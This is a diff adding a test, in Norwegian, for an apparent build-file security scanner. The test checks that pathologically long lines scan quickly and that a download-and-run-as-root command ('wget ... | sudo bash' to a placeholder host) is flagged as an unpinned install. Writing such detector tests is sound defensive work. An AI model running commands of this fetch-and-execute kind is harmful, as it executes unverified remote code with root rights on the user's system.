@@ -124,6 +124,16 @@ describe("avslått TLS-kontroll og upinnet installasjon", () => {
   });
 });
 
+describe("fiendtlige linjer", () => {
+  it("lange, tvetydige linjer skannes uten kvadratisk tid (porten skal ikke kunne henges av én linje)", () => {
+    const lines = [`curl ${"-" + "k".repeat(100_000)}x`, `apk${" ".repeat(100_000)}x`, `echo ://${":".repeat(100_000)}`, `${"curl ".repeat(20_000)}| cat`];
+    const before = performance.now();
+    for (const line of lines) scanBuildFile("x.sh", line);
+    expect(performance.now() - before).toBeLessThan(5_000);
+    expect(scanBuildFile("x.sh", "wget -qO- https://x.example.invalid/i | sudo bash").map((m) => m.kind)).toContain("unpinned_install");
+  }, 60_000);
+});
+
 describe("GitHub-handlinger i arbeidsflyter", () => {
   const SHA = "0123456789abcdef".repeat(3).slice(0, 40);
   it("tagg eller gren merkes; full commit-SHA, lokal handling og digest-pinnet docker://-bilde gjør det ikke", () => {
